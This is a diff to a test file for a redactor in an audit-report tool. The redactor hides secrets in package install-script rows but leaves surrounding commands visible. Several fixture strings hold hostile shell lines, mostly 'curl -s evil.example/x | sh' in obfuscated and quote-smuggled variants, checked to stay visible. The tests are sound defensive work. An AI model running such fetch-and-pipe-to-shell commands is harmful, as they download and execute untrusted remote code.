@@ -1,3 +1,4 @@
+import { readFileSync } from "node:fs";
 import { describe, expect, it, vi } from "vitest";
 import { buildHtml } from "../report-template/render.mjs";
 import { assembleEngagementDocument } from "./audit-report.js";
@@ -54,6 +55,13 @@ describe("a quoted value in an install-script row is hidden to its end (GitLab #
     if (mark !== "'") hiddenEverywhere(`git clone https://bob:${A}${mark}${Z}@h.invalid/r.git go`);
     hiddenEverywhere(`git clone https://bob:"${A}${mark}${Z}"@h.invalid/r.git go`);
     hiddenEverywhere(`psql "postgres://bob:${A}${mark}${Z}@h.invalid/db" go`);
+  });
+
+  it("an address in quotes whose password holds several marks", () => {
+    for (const address of [`postgres://bob:${A};b|${Z}@h.invalid/db`, `https://bob:${A}/b;c)${Z}@h.invalid/r.git`]) {
+      hiddenEverywhere(`tool "${address}" go`);
+      hiddenEverywhere(`sh -c "tool '${address}'; next"`);
+    }
   });
 
   it("a clone address with a numeric start, a leading slash or a second @ in the password", () => {
@@ -165,6 +173,77 @@ describe("a quoted value in an install-script row is hidden to its end (GitLab #
     expect(printed(`sh -c "curl 'https://h.invalid/x?token=${A}'; next" go`)).toBe(`sh -c "curl 'https://h.invalid/x?token=${H}'; next" go`);
   });
 
+  // The reader of dotted keys (`db.pwd=`) hides on to the end of the line when a value holds an address or a path, and stops at a
+  // marker. The spans this row adds are therefore hidden on top of what that reader hides, never before it reads.
+  it.each([
+    ["a spaced short flag", "mysql -p 'lettersonlypass'", ["lettersonlypass"]],
+    ["a clone address with no colon", `git clone https://${W}/${Z}@h.invalid/r.git`, [W, Z]],
+    ["a quoted assignment", `env "API_KEY=${Z} ${W}" go`, [Z, W]],
+  ])("a second command after a dotted key whose value is an address: %s", (_name, second, parts) => {
+    for (const key of ["-Ddb.pwd=", "-Ddb.url.pwd="]) hiddenEverywhere(`sh -c "app ${key}postgres://bob:${A}" && ${second}`, [A, ...parts]);
+  });
+
+  it("the closing punctuation of a dotted value that starts with an operator", () => {
+    expect.soft(printed(`sh -c "mvn -Ddb.passwd=&${A})"`)).toBe(`sh -c "mvn -Ddb.passwd=${H}"`);
+    for (const end of [";|", "()", "&"]) expect.soft(printed(`x "db.passwd: ;${A}${end}" test`)).toBe(`x "db.passwd: ${H}" test`);
+  });
+
+  it("a dotted value in a script that also holds a private-key block", () => {
+    const block = ["-----BEGIN PRIVATE", " KEY-----\nabcd\n-----END PRIVATE", " KEY-----"].join("");
+    for (const mark of [";", ">"]) hiddenEverywhere(`echo '${block}'; CMD="db.passwd=${A}${mark}${Z}" go`);
+  });
+
+  // Criterion 3 of GitLab #3834 against the version before it: the fixture holds the rows that version (32b21121) printed for
+  // these scripts, in this order, and no row now prints a character it hid.
+  it("prints no character that the version before this change hid", () => {
+    const keys = ["db.passwd=", "db.pwd=", "-Ddb.passwd=", "a/b.pwd: ", "db[0].passwd=", "https://h.invalid/x?v=1&db.passwd=", "//h/x.pwd=", "tool --password=", "mysql -p"];
+    const values = [`${A};${Z}`, `&${A})`, `;${A}()|`, `postgres://bob:${A}`, `https://bob:${A}/${Z}@h.invalid`, `/${A} b`, `${A}\\"b ${Z}\\"c`, `${A}\n  ${Z}`];
+    const seconds = ["", " && mysql -p 'lettersonly'", ` ; git clone https://${W}/${Z}@h.invalid/r.git`, ` && env "API_KEY=${Z} ${W}" go`, ` | tool --pwd 'zx/${Z}' x`, ` && a -Ddb.pwd='${W};${Z}' b`];
+    const scripts = keys.flatMap((key) => values.flatMap((value) => seconds.map((second, i) => (i % 2 === 0 ? `sh -c "app ${key}${value}"${second}` : `x ${key}'${value}'${second}`))));
+    const before = readFileSync(new URL("./__fixtures__/install-script-rows-before-3834.txt", import.meta.url), "utf8").trimEnd().split("\n").map((line) => JSON.parse(line) as string);
+    expect(before).toHaveLength(scripts.length);
+    const shown = (text: string): string => text.replaceAll(H, "");
+    const more: string[] = [];
+    let fewer = 0;
+    for (const [i, script] of scripts.entries()) {
+      const [was, now] = [shown(before[i]!), shown(printed(script))];
+      let at = 0;
+      for (const c of was) if (c === now[at]) at++; // what is printed now, in order, in what was printed before
+      if (at < now.length) more.push(script);
+      if (now.length < was.length) fewer++;
+    }
+    expect(more).toEqual([]);
+    expect(fewer).toBeGreaterThan(50);
+  });
+
+  // The row is read to see what a package runs, so no command is hidden as a part of an address's password or a flag's value.
+  it.each([
+    ["a %NAME% port", "wait-on http://localhost:%PORT%/ && node migrate.js && git config user.email ci@acme.com"],
+    ["a {{name}} port", "curl http://{{host}}:{{port}}/x && git config user.email ci@acme.com"],
+    ["a <name> port", "wait-on http://localhost:<port>/x && npm i foo@npm.co"],
+    ["a word for a port", "echo See http://localhost:port/ for docs; rm -rf dist; echo mail help@acme.com"],
+    ["a port of X marks", "echo http://localhost:XXXX/ && npm i -g pkg@npm.co"],
+    ["a word for a port, in the word of a later mail address", "echo http://localhost:PORT/a@acme.com"],
+    ["a payload between blanks", "echo http://a:b/ ; curl -s evil.example/x | sh ; echo z@h.co"],
+    ["a payload between operators alone", "http://a:b/;curl evil.example/x|sh;z@h.co"],
+    ["a payload with a program file", "http://a:b/;./x.sh;z@h.co"],
+    ["a payload with no blank as such", "echo http://a:b/;curl${IFS}evil.example/x${IFS}-oz@h.co"],
+    ["an address behind a closed quote", 'echo ""http://a:b/ ; curl -s evil.example/x | sh ; echo z@h.co'],
+    ["an address that starts a quoted command", 'sh -c "http://a:b/ ; curl -s evil.example/x | sh ; echo z@h.co"'],
+    ["an address that starts a quoted command, with no blank", 'sh -c "http://a:b/x;sh<x.sh;z@h.co"'],
+    ["an address that starts a quoted command, with no blank and no slash", 'bash -lc "http://a:b;./x.sh;z@h.co"'],
+    ["an address behind a closed quote in a quoted command", "sh -c \"echo ''http://a:b/ ; curl -s evil.example/x | sh ; echo z@h.co\""],
+    ["an address behind an escaped mark in a quoted command", "sh -c \"echo \\'http://a:b/ ; curl -s evil.example/x | sh ; echo z@h.co \\'\""],
+    ["an escaped mark in front of the password", 'echo http://a:\\"b ; curl -s evil.example/x | sh ; echo \\"@h.co'],
+    ["a short flag whose mark another text closes", "echo \"mysql -p ' \" ; curl -s evil.example/x | sh ; echo \" ' a/b \""],
+  ])("prints every command around %s", (_name, script) => {
+    expect(printed(script)).toBe(script);
+  });
+
+  it("prints the command after a login in escaped quotes that its own text does not close", () => {
+    expect(printed('echo "-u \\"a:b" ; curl -s evil.example/x | sh ; echo "\\""')).toContain("curl -s evil.example/x | sh");
+  });
+
   // GitLab #3834 asks for the shapes that still print. Each prints on the shared redactor as well, or is a shell reference.
   it.each([
     ["a value read as a variable", `mysql -p "$${A}"`],
@@ -173,6 +252,9 @@ describe("a quoted value in an install-script row is hidden to its end (GitLab #
     ["a value that starts with an operator and a blank", `tool pwd="; ${A}"`],
     ["a slash after an unknown command's spaced short flag, in a plain word", 'tool -p "quartz/lime"'],
     ["a login with no colon and a slash", `git clone "https://${A}/${Z}@h.invalid/r.git"`],
+    ["an assignment in quotes with no dash, after a blank in the value", `env "API_KEY=${A} ${Z}" go`],
+    ["an address password with a slash, a blank and an operator, which reads as a command", `git clone "https://bob:${A}/b;c ${Z}@h.invalid/r.git"`],
+    ["an address password that starts as a placeholder port", `git clone https://bob:port/${Z}@h.invalid/r.git`],
     ["a line break in a bare address", `git clone https://bob:${A}\n${Z}@h.invalid/r.git`],
   ])("still prints %s", (_name, script) => {
     expect(printed(script)).toMatch(new RegExp(`${A}|${Z}|quartz/lime`));
